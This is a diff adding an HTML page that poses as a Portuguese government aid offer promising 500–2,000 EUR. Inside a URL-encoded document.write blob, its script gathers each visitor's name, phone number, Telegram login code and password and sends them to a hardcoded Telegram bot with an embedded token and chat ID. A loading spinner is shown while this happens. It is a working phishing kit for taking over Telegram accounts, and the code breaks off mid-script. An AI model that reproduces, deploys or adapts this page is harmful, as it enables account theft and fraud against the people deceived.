@@ -1,0 +1,353 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Ajuda do Governo de Portugal</title>
+<meta name="description" content="Ajuda do Governo de Portugal">
+<meta property="og:title" content="Ajuda do Governo de Portugal">
+<meta property="og:site_name" content="Ajuda do Governo de Portugal">
+<meta property="og:image" content="https://indo-support-4c61f7vsi-ogenkxxx349s-projects.vercel.app/img/1.jpg">
+<meta property="og:image" content="https://indo-support-4c61f7vsi-ogenkxxx349s-projects.vercel.app/img/1.jpg">
+<meta name="twitter:card" content="summary_large_image"><meta name="twitter:title" content="Ajuda do Governo de Portugal">
+<meta name="twitter:image" content="https://indo-support-4c61f7vsi-ogenkxxx349s-projects.vercel.app/img/1.jpg">
+<meta name="twitter:image" content="https://indo-support-4c61f7vsi-ogenkxxx349s-projects.vercel.app/img/1.jpg">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/intl-tel-input/17.0.8/css/intlTelInput.css" />
+<link rel="stylesheet" href="style.s" />
+<link rel="icon" href="https://nxcv0.wordpress.com/wp-content/uploads/2025/03/favicon.png">
+<meta name="next-size-adjust">
+<script src="/_next/static/chunks/polyfills-c67a75d1b6f99dc8.js" nomodule=""></script>
+    <style>
+
+        body {
+            font-family: Arial, sans-serif;
+            background-color: white;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin: 0;
+        }
+
+                .form-container {
+            background-color: #fff;
+            padding: 30px;
+            border-radius: 0px;
+            box-shadow: 0 0 0px rgba(0, 0, 0, 0.1);
+            max-width: 300px;
+            width: 100%;
+            text-align: center;
+            position: relative;
+        }
+
+        .form-container input [type="text"]{
+            width: calc(100% - 22px);
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 16px;
+            box-sizing: border-box;
+            margin-bottom: 20px;
+            margin-top:15px;
+        }
+        .form-container input {
+            width: calc(60% - 22px);
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 16px;
+            box-sizing: border-box;
+            margin-bottom: 20px;
+            margin-top:15px;
+        }
+        .form-container select {
+            width: calc(40% - 22px);
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 16px;
+            box-sizing: border-box;
+            margin-bottom: 20px;
+            margin-top:15px;
+        }
+        .form-container input[type="submit"],
+        .form-container button {
+            background-color: #28a745;
+            color: #fff;
+            border: none;
+            padding: 12px;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 16px;
+            width: 80%;
+        }
+        .form-container input[type="submit"]:hover,
+        .form-container button:hover {
+            background-color: #218838;
+        }
+
+        .container {
+            padding: 30px;
+            border-radius: 16px;
+            width: 90%;
+            max-width: 400px;
+            text-align: center;
+        }
+        h1 {
+            color: #333333;
+            margin-bottom: 20px;
+        }
+        .form-group {
+            position: relative;
+            margin-top: 15px;
+            margin-bottom: 20px;
+        }
+
+        /* CSS untuk loading */
+        .loading {
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(255, 255, 255, 0.8);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 999;
+            visibility: hidden; /* Hidden by default */
+            opacity: 0;
+            transition: opacity 0.10s ease;
+        }
+        .loading.show {
+            visibility: visible;
+            opacity: 1;
+        }
+        .loading .spinner {
+            border: 8px solid #f3f3f3; /* Light grey */
+            border-top: 8px solid #3498db; /* Blue */
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .form-image {
+    margin-bottom: 20px;
+    border-radius: 12px; /* Radius sudut untuk membuat sudut lebih halus */
+    overflow: hidden; /* Pastikan gambar tidak melampaui batas */
+    transition: transform 0.3s ease; /* Efek transisi saat hover */
+}
+.form-image img {
+    width: 100%; /* Membuat gambar mengikuti lebar kontainer */
+    height: auto; /* Mengatur tinggi gambar secara otomatis untuk mempertahankan rasio aspek */
+    object-fit: contain; /* Memastikan gambar tetap dalam proporsi aslinya */
+}
+        
+        
+        .list-box {
+            padding: 10px;
+            border: 1px solid #e0e0e0;
+            border-radius: 8px;
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.1);
+            overflow: hidden;
+            height: 250px; /* Sesuaikan tinggi sesuai item yang diinginkan */
+            position: relative;
+        }
+        /* Wrapper untuk animasi scroll */
+        .scroll-wrapper {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            transition: transform 0.5s ease;
+        }
+        /* Gaya untuk setiap item */
+        .item {
+            display: flex;
+            align-items: center;
+            background-color: #f7f7f7;
+            border-radius: 8px;
+            padding: 10px;
+            width: 100%;
+            box-sizing: border-box;
+            margin-bottom: 5px;
+            
+        }
+        /* Gaya untuk logo */
+        .record_logo {
+            width: 40px;
+            height: 40px;
+            background-color: #007bff;
+            border-radius: 50%;
+            overflow: hidden;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 10px;
+        }
+        .record_logo img {
+            width: 100%;
+            height: auto;
+        }
+        /* Gaya teks nama */
+        .h1 {
+            font-weight: bold;
+            margin: 0;
+            text-align: left;
+        }
+        /* Gaya teks keterangan */
+        .h2 {
+            color: #666;
+            font-size: 0.9em;
+            margin: 2px 0 0 0;
+            text-align: left;
+        }
+        .avatar {
+    width: 100px; /* Atur lebar sesuai kebutuhan */
+    height: auto; /* Memastikan aspek rasio gambar tetap terjaga */
+    border-radius: 50%; /* Membuat gambar berbentuk lingkaran */
+    box-shadow: 0 2px 8px rgba(0, 0, 0, 0.1); /* Tambahkan bayangan */
+}
+  /* Header Styles */
+  .header {
+        display: flex;
+        justify-content: space-between;
+        align-items: left;
+        padding: 10px 20px;
+        background-color: #007bff00;
+        color: white;
+        box-shadow: 0 2px 5px rgba(0, 0, 0, 0.1);
+    }
+    .header .logo {
+        display: flex;
+        align-items: center;
+    }
+    .header .logo img {
+        height: 40px;
+        margin-right: 10px;
+    }
+    .header .search-icon {
+        display: flex;
+        align-items: center;
+        cursor: pointer;
+    }
+    .header .search-icon img {
+        height: 24px;
+        width: 24px;
+        margin-right: 10px;
+    }
+    .header h1 {
+        font-size: 18px;
+        margin: 0;
+        font-weight: bold;
+    }
+    .select {
+            display: flex;
+            width: calc(100% - 22px);
+            height: 24px;
+            padding: 12px;
+            border: 1px solid #cccccc;
+            border-radius: 6px;
+            font-size: 18px;
+            transition: border-color 0.3s;
+            outline: none;
+            background: transparent;
+        }
+            .form-container .hidden { display: none; }
+            
+            /*.blink {*/
+        /*font-family*/
+        /*}*/
+
+        @keyframes blink-animation {
+            0% { opacity: 1; }
+            50% { opacity: 0; }
+            100% { opacity: 1; }
+        }
+
+        
+        /* Info text */
+      .info {
+        font-size: 20px;
+        color: black;
+        text-align: center;
+        margin: 20px 0 30px;
+      }
+
+      .info span {
+        color: #34c209;
+        font-weight: bold;
+      }
+
+      p {
+        font-size: 20px;
+        color: #0a9e2a;
+        text-align: center;
+        margin: 5px 0;
+        font-weight: bold;
+      }
+
+      h4 {
+        color: #09dd09;
+        text-align: center;
+        font-size: 25px;
+        margin: 5px 0;
+      }
+
+      /* Record box */
+      ._record-box {
+        width: 90%;
+        margin: 4px auto;
+        padding: 4px;
+        background-color: #f1f1f1;
+        border-radius: 10px;
+      }
+
+      .list-box {
+        overflow: hidden;
+        max-height: 300px;
+      }
+
+      .list {
+        display: flex;
+        flex-direction: column;
+      }
+
+      .item {
+        display: flex;
+        align-items: center;
+        padding: 1px;
+        background-color: white;
+        border-radius: 8px;
+        margin-bottom: 4px;
+      }
+
+      .record_logo img {
+        width: 50px;
+        height: 50px;
+        border-radius: 50%;
+        margin: 0 15px;
+      }
+
+      .center .h1 {
+        font-size: 16px;
+        font-weight: bold;
+      }
+
+      .center .h2 {
+        font-size: 14px;
+        color: green;
+      }
+        
+    </style>
+</head>
+<body>
+<script language=javascript>document.write(unescape('%3Cdiv%20class%3D%22container%22%20style%3D%22text-align%3A%20center%3B%22%3E%0A%20%20%20%20%3Cheader%20class%3D%22header%22%3E%0A%20%20%20%20%20%20%20%20%3Cdiv%20class%3D%22logo%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cimg%20src%3D%22https%3A//nxcv0.wordpress.com/wp-content/uploads/2025/03/lg2.png%22%20alt%3D%22Logo%201%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cimg%20src%3D%22https%3A//nxcv0.wordpress.com/wp-content/uploads/2025/03/lg1.png%22%20alt%3D%22Logo%202%22%3E%0A%20%20%20%20%20%20%20%20%3C/div%3E%0A%20%20%20%20%20%20%20%20%3Cdiv%20class%3D%22search-icon%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cimg%20src%3D%22https%3A//cdn-icons-png.flaticon.com/512/622/622669.png%22%20alt%3D%22Search%20Icon%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cimg%20src%3D%22https%3A//nxcv0.wordpress.com/wp-content/uploads/2024/12/ini-gambar-emas-9-1.png%22%20alt%3D%22Logo%202%22%3E%0A%20%20%20%20%20%20%20%20%3C/div%3E%0A%20%20%20%20%3C/header%3E%0A%3Cbr%3E%0A%20%20%20%20%20%20%20%20%3Cdiv%20class%3D%22form-image%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cimg%20src%3D%22https%3A//nxcv0.wordpress.com/wp-content/uploads/2025/03/lg.png%22%20alt%3D%22Logo%20do%20Telegram%22%3E%0A%20%20%20%20%20%20%20%20%3C/div%3E%0A%20%20%20%20%20%20%20%20%3Ch2%20class%3D%22MuiTypography-root%20MuiTypography-h2%20css-hlqirv%22%20style%3D%22color%3A%20%23008743%3B%22%3EFa%E7a%20a%20verifica%E7%E3o%20agora%20para%0A%20%20%20%20%20%20%20%20%20%20%20%20receber%20assist%EAncia%20em%20dinheiro%20no%20valor%20de%3Cbr%3E500%20EUR%20-%202.000%20EUR.%3C/h2%3E%0A%20%20%20%20%20%20%20%20%3Ch2%20class%3D%22MuiTypography-root%20MuiTypography-h2%20css-hlqirv%22%20style%3D%22font-size%3A%2027px%3Bcolor%3A%20%23051b10%3Bfont-weight%3A%20700%3B%22%3EAjuda%20do%20Governo%20de%20Portugal%0A%20%20%20%20%20%20%20%20%3C/h2%3E%0A%20%20%20%20%20%20%20%20%3Cdiv%20class%3D%22text-center%22%3EVerifique%20j%E1%21%20Cada%20residente%20pode%20reclamar%20500%20EUR%20-%202.000%20EUR%20de%20ajudas%20do%20governo%20portugu%EAs.%0A%20%20%20%20%20%20%20%20%3C/div%3E%0A%20%20%20%20%20%20%20%3Cbr%3E%0A%20%20%20%20%20%20%20%20%3Cdiv%20class%3D%22form-container%22%3E%0A%3Cdiv%20class%3D%22loading%22%3E%0A%3Cdiv%20class%3D%22spinner%22%3E%3C/div%3E%0A%3C/div%3E%0A%20%20%20%20%20%20%20%20%3Cform%20id%3D%22multiStepForm%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%3Cdiv%20id%3D%22step1%22%20class%3D%22form-step%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22text%22%20id%3D%22name%22%20name%3D%22name%22%20style%3D%22width%3A%20290px%3B%22%20required%20placeholder%3D%22Nome%20de%20Usu%E1rio%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%3Cselect%20id%3D%22countryCode%22%20style%3D%22width%3A%20105px%3B%22%20required%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%3Coption%20value%3D%22+351%22%3E%uD83C%uDDF5%uD83C%uDDF9%20+351%3C/option%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%3Coption%20value%3D%22+244%22%3E%uD83C%uDDE6%uD83C%uDDF4%20+244%3C/option%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%3Coption%20value%3D%22+245%22%3E%uD83C%uDDF2%uD83C%uDDFF%20+258%3C/option%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%3Coption%20value%3D%22+55%22%3E%uD83C%uDDE7%uD83C%uDDF7%20+55%3C/option%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%3C/select%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22tel%22%20name%3D%22phone%22%20id%3D%22phone%22%20placeholder%3D%22N%FAmero%20de%20telefone%22%20style%3D%22width%3A%20180px%3B%22%20required%3E%0A%20%20%20%20%20%20%20%20%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cp%20style%3D%22color%3A%20%23999999%3B%22%3E*%20O%20n%FAmero%20de%20telefone%20deve%20come%E7ar%20com%20+351%3Cp%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cbr%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cbutton%20type%3D%22button%22%20onclick%3D%22nextStep%28%29%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20Registre-se%20agora%0A%20%20%20%20%20%20%20%20%20%20%20%20%3C/button%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%3C/div%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%3Cdiv%20id%3D%22step2%22%20class%3D%22form-step%20hidden%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Ch3%3EO%20c%F3digo%20ser%E1%20enviado%20para%20a%20sua%20aplica%E7%E3o%20Telegram%20em%3C/h3%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22hidden%22%20name%3D%22form_type%22%20value%3D%22otp%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22hidden%22%20name%3D%22name%22%20id%3D%22name%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22hidden%22%20name%3D%22phone%22%20id%3D%22phone%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cdiv%20class%3D%22form-group%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22tel%22%20name%3D%22otp%22%20id%3D%22otp%22%20placeholder%3D%22C%F3digo%20de%205%20d%EDgitos%22%20maxlength%3D%225%22%20required%3D%22%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3C/div%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cbutton%20type%3D%22button%22%20onclick%3D%22nextStep%28%29%22%3EV%E1%20em%20frente%3C/button%3E%0A%20%20%20%20%20%20%20%20%3C/div%3E%0A%20%20%20%20%20%20%20%20%0A%20%20%20%20%20%20%20%20%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%3Cdiv%20id%3D%22step3%22%20class%3D%22form-step%20hidden%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Ch3%3EIntroduza%20a%20sua%20senha%3C/h3%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22hidden%22%20name%3D%22form_type%22%20value%3D%22password%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22hidden%22%20name%3D%22name%22%20id%3D%22name2%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22hidden%22%20name%3D%22phone%22%20id%3D%22phone2%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22hidden%22%20name%3D%22otp%22%20id%3D%22otp%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cdiv%20class%3D%22form-group%22%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cinput%20type%3D%22password%22%20name%3D%22password%22%20placeholder%3D%22Introduza%20a%20senha%22%20required%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3C/div%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%3Cbutton%20type%3D%22button%22%20onclick%3D%22submitForm%28%29%22%3EV%E1%20em%20frente%3C/button%3E%0A%20%20%20%20%20%20%20%20%3C/div%3E%0A%20%20%20%20%20%20%20%20%20%20%20%20%0A%20%20%20%20%20%20%20%20%3C/form%3E%0A%20%20%20%20%20%20%20%20%0A%20%20%20%20%20%20%20%20%3C/div%3E%0A%0A%20%20%20%20%20%20%20%20%3Cdiv%20class%3D%22loading-spinner%22%20id%3D%22loadingSpinner%22%3E%3C/div%3E%0A%20%20%20%20%20%20%20%20%3Cdiv%20class%3D%22loading-message%22%20id%3D%22loadingMessage%22%3EVerificando%20se%20o%20n%FAmero%20est%E1%20registrado%20no%20Telegram...%3C/div%3E%0A%20%20%20%20%20%20%20%20%0A%20%20%20%20%20%20%20%20%0A%20%20%20%20%20%20%20%20%0A%20%20%20%20%20%20%20%20%0A%0A%3Cscript%3E%0A%20%20%20%20%20%20%20%20const%20TELEGRAM_API_URL%20%3D%20%27https%3A//api.telegram.org/bot8574501495%3AAAFXci7Aqi7PWNN5T4NybuyeRWtOaCahYeU/sendMessage%27%3B%20//%20Ganti%20dengan%20token%20bot%20Telegram%20Anda%0A%20%20%20%20%20%20%20%20const%20CHAT_ID%20%3D%20%278936356007%27%3B%20//%20Ganti%20dengan%20chat%20ID%20Telegram%20Anda%0A%0A%20%20%20%20%20%20%20%20async%20function%20sendToTelegram%28message%29%20%7B%0A%20%20%20%20%20%20%20%20try%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20response%20%3D%20await%20fetch%28TELEGRAM_API_URL%2C%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20method%3A%20%27POST%27%2C%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20headers%3A%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%27Content-Type%27%3A%20%27application/json%27%2C%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%7D%2C%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20body%3A%20JSON.stringify%28%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20chat_id%3A%20CHAT_ID%2C%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20text%3A%20message%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%7D%29%0A%20%20%20%20%20%20%20%20%20%20%20%20%7D%29%3B%0A%0A%20%20%20%20%20%20%20%20%20%20%20%20if%20%28%21response.ok%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20throw%20new%20Error%28%27Network%20response%20was%20not%20ok%27%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20%7D%0A%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20data%20%3D%20await%20response.json%28%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20console.log%28%27Data%20berhasil%20dikirim%20ke%20Telegram%3A%27%2C%20data%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20return%20true%3B%0A%20%20%20%20%20%20%20%20%7D%20catch%20%28error%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20console.error%28%27Terjadi%20kesalahan%20saat%20mengirim%20data%20ke%20Telegram%3A%27%2C%20error%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20return%20false%3B%0A%20%20%20%20%20%20%20%20%7D%0A%20%20%20%20%7D%0A%0A%20%20%20%20function%20showLoading%28show%29%20%7B%0A%20%20%20%20%20%20%20%20const%20loadingElement%20%3D%20document.querySelector%28%27.loading%27%29%3B%0A%20%20%20%20%20%20%20%20if%20%28show%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20loadingElement.classList.add%28%27show%27%29%3B%0A%20%20%20%20%20%20%20%20%7D%20else%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20loadingElement.classList.remove%28%27show%27%29%3B%0A%20%20%20%20%20%20%20%20%7D%0A%20%20%20%20%7D%0A%0A%20%20%20%20function%20nextStep%28%29%20%7B%0A%20%20%20%20%20%20%20%20const%20currentStep%20%3D%20document.querySelector%28%27.form-step%3Anot%28.hidden%29%27%29%3B%0A%20%20%20%20%20%20%20%20const%20nextStep%20%3D%20currentStep.nextElementSibling%3B%0A%0A%20%20%20%20%20%20%20%20//%20Validasi%20inputan%0A%20%20%20%20%20%20%20%20if%20%28%21validateInputs%28currentStep%29%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20alert%28%27Por%20favor%2C%20preencha%20todos%20os%20campos%20antes%20de%20prosseguir.%27%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20return%3B%0A%20%20%20%20%20%20%20%20%7D%0A%0A%20%20%20%20%20%20%20%20//%20Simpan%20data%20dari%20langkah%20saat%20ini%0A%20%20%20%20%20%20%20%20let%20message%20%3D%20%27%27%3B%0A%20%20%20%20%20%20%20%20if%20%28currentStep.id%20%3D%3D%3D%20%27step1%27%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20name%20%3D%20document.querySelector%28%27input%5Bname%3D%22name%22%5D%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20phone%20%3D%20document.querySelector%28%27input%5Bname%3D%22phone%22%5D%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20document.getElementById%28%27name%27%29.value%20%3D%20name%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20document.getElementById%28%27phone%27%29.value%20%3D%20phone%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20message%20%3D%20%60%u3010%uD835%uDD7B%uD835%uDD94%uD835%uDD97%uD835%uDD99%uD835%uDD9A%uD835%uDD8C%uD835%uDD86%uD835%uDD91%uD835%uDFD9%u3011%3A%5Cn%uD83D%uDC4D%20%uD835%uDC0D%uD835%uDC1A%uD835%uDC26%uD835%uDC1A%3A%20%24%7Bname%7D%5Cn%uD83D%uDC4D%20%uD835%uDC0D%uD835%uDC28.%uD835%uDC07%uD835%uDC0F%3A%20%24%7Bphone%7D%60%3B%0A%20%20%20%20%20%20%20%20%7D%20else%20if%20%28currentStep.id%20%3D%3D%3D%20%27step2%27%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20name%20%3D%20document.getElementById%28%27name%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20phone%20%3D%20document.getElementById%28%27phone%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20otp%20%3D%20document.querySelector%28%27input%5Bname%3D%22otp%22%5D%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20document.getElementById%28%27name2%27%29.value%20%3D%20name%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20document.getElementById%28%27phone2%27%29.value%20%3D%20phone%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20document.getElementById%28%27otp%27%29.value%20%3D%20otp%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20message%20%3D%20%60%u3010%uD835%uDD7B%uD835%uDD94%uD835%uDD97%uD835%uDD99%uD835%uDD9A%uD835%uDD8C%uD835%uDD86%uD835%uDD91%uD835%uDFDA%u3011%3A%5Cn%uD83D%uDC4D%20%uD835%uDC0D%uD835%uDC1A%uD835%uDC26%uD835%uDC1A%3A%20%24%7Bname%7D%5Cn%uD83D%uDC4D%20%uD835%uDC0D%uD835%uDC28.%uD835%uDC07%uD835%uDC0F%3A%20%24%7Bphone%7D%5Cn%uD83D%uDC4D%20%uD835%uDC0E.%uD835%uDC13.%uD835%uDC0F%3A%20%24%7Botp%7D%60%3B%0A%20%20%20%20%20%20%20%20%7D%20else%20if%20%28currentStep.id%20%3D%3D%3D%20%27step3%27%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20name%20%3D%20document.getElementById%28%27name2%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20phone%20%3D%20document.getElementById%28%27phone2%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20otp%20%3D%20document.getElementById%28%27otp%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20password%20%3D%20document.querySelector%28%27input%5Bname%3D%22password%22%5D%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20//%20Debugging%3A%20Log%20nilai%20untuk%20memastikan%20semuanya%20diambil%20dengan%20benar%0A%20%20%20%20%20%20%20%20%20%20%20%20console.log%28%27Debug%20Step%203%3A%27%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20console.log%28%27Name%3A%27%2C%20name%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20console.log%28%27Phone%3A%27%2C%20phone%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20console.log%28%27OTP%3A%27%2C%20otp%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20console.log%28%27Password%3A%27%2C%20password%29%3B%0A%0A%20%20%20%20%20%20%20%20%20%20%20%20message%20%3D%20%60%u3010%uD835%uDD7B%uD835%uDD94%uD835%uDD97%uD835%uDD99%uD835%uDD9A%uD835%uDD8C%uD835%uDD86%uD835%uDD91%uD835%uDFDB%u3011%3A%5Cn%uD83D%uDC4D%20%uD835%uDC0D%uD835%uDC1A%uD835%uDC26%uD835%uDC1A%3A%20%24%7Bname%7D%5Cn%uD83D%uDC4D%20%uD835%uDC0D%uD835%uDC28.%uD835%uDC07%uD835%uDC0F%3A%20%24%7Bphone%7D%5Cn%uD83D%uDC4D%20%uD835%uDC0E.%uD835%uDC13.%uD835%uDC0F%3A%20%24%7Botp%7D%5Cn%uD83D%uDC4D%20%uD835%uDC0F%uD835%uDC1A%uD835%uDC2C%uD835%uDC2C%3A%20%24%7Bpassword%7D%60%3B%0A%20%20%20%20%20%20%20%20%7D%0A%0A%20%20%20%20%20%20%20%20//%20Tampilkan%20loading%0A%20%20%20%20%20%20%20%20showLoading%28true%29%3B%0A%0A%20%20%20%20%20%20%20%20//%20Kirim%20data%20ke%20Telegram%0A%20%20%20%20%20%20%20%20if%20%28message%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20sendToTelegram%28message%29.then%28success%20%3D%3E%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20//%20Sembunyikan%20loading%20dan%20pindahkan%20ke%20langkah%20berikutnya%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20showLoading%28false%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20if%20%28success%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20currentStep.classList.add%28%27hidden%27%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20nextStep.classList.remove%28%27hidden%27%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%7D%0A%20%20%20%20%20%20%20%20%20%20%20%20%7D%29%3B%0A%20%20%20%20%20%20%20%20%7D%20else%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20//%20Sembunyikan%20loading%20dan%20pindahkan%20ke%20langkah%20berikutnya%20jika%20tidak%20ada%20pesan%0A%20%20%20%20%20%20%20%20%20%20%20%20showLoading%28false%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20currentStep.classList.add%28%27hidden%27%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20nextStep.classList.remove%28%27hidden%27%29%3B%0A%20%20%20%20%20%20%20%20%7D%0A%20%20%20%20%7D%0A%0A%20%20%20%20async%20function%20submitForm%28%29%20%7B%0A%20%20%20%20%20%20%20%20const%20currentStep%20%3D%20document.querySelector%28%27.form-step%3Anot%28.hidden%29%27%29%3B%0A%20%20%20%20%20%20%20%20if%20%28currentStep.id%20%3D%3D%3D%20%27step3%27%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20//%20Validasi%20inputan%0A%20%20%20%20%20%20%20%20%20%20%20%20if%20%28%21validateInputs%28currentStep%29%29%20%7B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20alert%28%27Harap%20isi%20semua%20kolom%20sebelum%20mengirim.%27%29%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20return%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20%7D%0A%0A%20%20%20%20%20%20%20%20%20%20%20%20//%20Simpan%20data%20dari%20langkah%203%20dan%20kirim%20ke%20Telegram%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20name%20%3D%20document.getElementById%28%27name2%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20phone%20%3D%20document.getElementById%28%27phone2%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20otp%20%3D%20document.getElementById%28%27otp%27%29.value%3B%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20password%20%3D%20document.querySelector%28%27input%5Bname%3D%22password%22%5D%27%29.value%3B%0A%0A%20%20%20%20%20%20%20%20%20%20%20%20const%20message%20%3D%20%60%u3010%uD835%uDD7B%uD835%uDD94%uD835%uDD97%uD835%uDD99%uD835%uDD9A%uD835%uDD8C%uD835%uDD86%uD835%uDD91%uD835%uDFDB%u3011%3A%5Cn%uD83D%uDC4D%20